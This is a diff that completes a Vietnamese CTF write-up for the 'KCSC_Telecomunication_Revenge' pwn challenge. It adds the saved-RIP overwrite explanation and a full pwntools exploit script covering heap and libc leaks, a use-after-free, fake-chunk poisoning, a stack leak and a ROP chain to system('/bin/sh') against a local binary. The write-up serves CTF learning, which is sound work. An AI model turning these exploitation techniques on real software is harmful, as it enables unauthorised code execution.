@@ -249,7 +249,7 @@ Lúc này đã có được địa chỉ libc:
 Đã có libc base để gọi system nhưng trước tiên cần có nơi để thực thi. Có thể tìm libc.sym['environ'] để leak stack rồi tính offset đến saved rip để ghi đè.
 
 Nãy ta đã overlap 0x701 lên các chunk nhỏ phía sau.
-Nếu gọi `contact_admin()` thì có thể ghi đè tới 0x200 BYTES.
+Nếu gọi `contact_admin()` thì có thể ghi đè 0x200 BYTES lên các chunk nhỏ đó.
 
 Tức ta hoàn toàn có khả năng ghi đè các con trỏ `*next` và `*prev`. Sau đó gọi lệnh đăng nhập rồi in dữ liệu ra.
 
@@ -280,8 +280,196 @@ log.info('stack leak:'+hex(stack_leak))
 
 ## 4. SAVED RIP OVERWRITE
 
-<img width="957" height="942" alt="image" src="https://github.com/user-attachments/assets/5497c6b7-68ae-4d6d-9308-6a1f750cce85" />
+<img width="957" height="942" alt="Screenshot 2026-12-15 171521(1)" src="https://github.com/user-attachments/assets/7336fd74-94bf-4105-a4c9-bde2e98dc131" />
 
-Bây giờ đã có 
+Tính offset từ địa chỉ stack leak được đến saved_rbp, vì tại đây ta xác định được các giá trị cố định để làm username và password.
+
+- username: 1
+- password: 0x100000000
+
+Bây giờ ghi đè địa chỉ saved_rbp vào con trỏ `*next` để login rồi edit. Ghi đè saved_rip bằng payload system('/bin/sh').
+
+- Script:
+
+Ghi đè con trỏ stack vào `*next`:
+```py
+saved_rbp=stack_leak-0x128
+payload=p64(saved_rbp)*2
+p.sendlineafter(b'choice:',b'10')
+p.sendlineafter(b'you?',payload)
+p.sendlineafter(b'history?',b'0')
+```
+
+Login:
+```py
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username:',b'\x01')
+p.sendafter(b'password:',p64(0x100000000))
+```
+Ghi đè saved_rip và exit:
+```py
+pop_rdi=libc.address+0x000000000002a3e5
+ret=libc.address+0x0000000000029139
+payload=p64(1)
+payload+=p64(ret)
+payload+=p64(pop_rdi) + p64(next(libc.search('/bin/sh')))
+p.sendlineafter(b'choice:',b'4')
+p.sendafter(b'username:',payload)
+p.sendafter(b'password:',p64(libc.sym['system']))
+p.sendafter(b'number:',b'9')
+
+p.sendlineafter(b'choice:',b'11')
+```
+
+# Result
+
+<img width="1123" height="792" alt="image" src="https://github.com/user-attachments/assets/3473a5a6-c1d2-4ebb-a526-138eb0fa7ef9" />
+
+- Scipt python:
+
+```py
+#!/usr/bin/env python3
+from pwn import *
+exe = ELF("./KCSC_Telecomunication_Revenge_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-linux-x86-64.so.2",checksec=False)
+context.binary = exe
+p=process(exe.path)
+
+#Heap leak
+p.sendlineafter(b'choice:',b'1')
+p.sendafter(b'username:',b'A'*0x20)
+p.sendafter(b'password:',b'A'*0x20)
+p.sendafter(b'number:',b'A'*0x10)
+p.sendlineafter(b'balance:',str(0x1010101010101010).encode())
+p.sendlineafter(b'(MB):',str(0x1010101010101010).encode())
+p.sendlineafter(b'minutes:',str(0x1010101010101010).encode())
+
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username:',b'A'*0x20)
+p.sendafter(b'password:',b'A'*0x20)
+
+
+p.sendlineafter(b'choice:',b'5')
+p.recvuntil(b'\x10'*0x18)
+heap_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('Heap Leak:'+hex(heap_leak))
+
+#Use-After-Free
+for i in range(20):
+    p.sendlineafter(b'choice:',b'1')
+    p.sendafter(b'username:',f'{i}'.encode())
+    p.sendafter(b'password:',f'{i}'.encode())
+    p.sendafter(b'number:',f'{i}'.encode())
+    p.sendlineafter(b'balance:',f'{i}'.encode())
+    p.sendlineafter(b'(MB):',f'{i}'.encode())
+    p.sendlineafter(b'minutes:',f'{i}'.encode())
+
+for i in range(2):
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username',f'{i}'.encode())
+    p.sendafter(b'password',f'{i}'.encode())
+    p.sendlineafter(b'choice:',b'8')
+    
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username',b'2')
+p.sendafter(b'password',b'2')
+p.sendlineafter(b'choice:',b'6')
+
+p.recvuntil(b'Phone: 2')
+p.recvuntil(b'Username: ')
+name1=u64(p.recv(6)+b'\x00\x00')
+print(hex(name1))
+
+#FAKE CHUNK 
+
+pos=heap_leak+0x100
+user0=heap_leak+0xa0
+xor=user0^((pos)>>12)
+log.info('fake chunk:'+hex(user0))
+p.sendlineafter(b'choice:',b'7')
+p.sendafter(b'username',p64(name1))
+p.sendafter(b'password',b'1')
+p.sendlineafter(b'choice:',b'4')
+p.sendafter(b'username:',p64(xor))
+p.sendafter(b'password:',b'1')
+p.sendafter(b'number:',b'1')
+
+p.sendlineafter(b'choice:',b'1')
+p.sendafter(b'username:',p64(name1))
+p.sendafter(b'password:',b'9')
+p.sendafter(b'number:',b'9')
+p.sendlineafter(b'balance:',b'9')
+p.sendlineafter(b'(MB):',b'9')
+p.sendlineafter(b'minutes:',b'9')
+
+p.sendlineafter(b'choice:',b'1')
+p.sendafter(b'username:',b'a')
+p.sendafter(b'password:',b'a')
+p.sendafter(b'number:',f'{pos}'.encode())
+p.sendlineafter(b'balance:',f'{heap_leak}'.encode())
+p.sendlineafter(b'(MB):',f'{0x701}'.encode())
+p.sendlineafter(b'minutes:',f'{name1}'.encode())
+
+p.sendlineafter(b'choice:',b'8')
+
+#LIBC LEAK
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username:',b'a')
+p.sendafter(b'password:',b'a')
+p.sendlineafter(b'choice:',b'10')
+p.sendlineafter(b'you?',b'b'*8)
+
+p.recvuntil(b'b'*8)
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-0x21b10a
+p.sendlineafter(b'history?',b'0')
+log.info('libc leak:'+hex(libc_leak))
+log.info('libc.address:'+hex(libc.address))
+
+
+#STACK LEAK
+
+payload=b'A'*8
+payload+=p64(libc.sym['environ']-0x40)
+p.sendlineafter(b'choice:',b'10')
+p.sendlineafter(b'you?',payload)
+p.sendlineafter(b'history?',b'0')
+
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username:',b'\x00')
+p.sendafter(b'password:',b'\x00')
+p.sendlineafter(b'choice:',b'5')
+
+p.recvuntil(b'Phone: ')
+stack_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('stack leak:'+hex(stack_leak))
+
+#SAVED RIP OVERWRITE
+saved_rbp=stack_leak-0x128
+payload=p64(saved_rbp)*2
+p.sendlineafter(b'choice:',b'10')
+p.sendlineafter(b'you?',payload)
+p.sendlineafter(b'history?',b'0')
+
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username:',b'\x01')
+p.sendafter(b'password:',p64(0x100000000))
+
+pop_rdi=libc.address+0x000000000002a3e5
+ret=libc.address+0x0000000000029139
+payload=p64(1)
+payload+=p64(ret)
+payload+=p64(pop_rdi) + p64(next(libc.search('/bin/sh')))
+p.sendlineafter(b'choice:',b'4')
+p.sendafter(b'username:',payload)
+p.sendafter(b'password:',p64(libc.sym['system']))
+p.sendafter(b'number:',b'9')
+
+p.sendlineafter(b'choice:',b'11')
+
+p.interactive()
+```
+
 
 
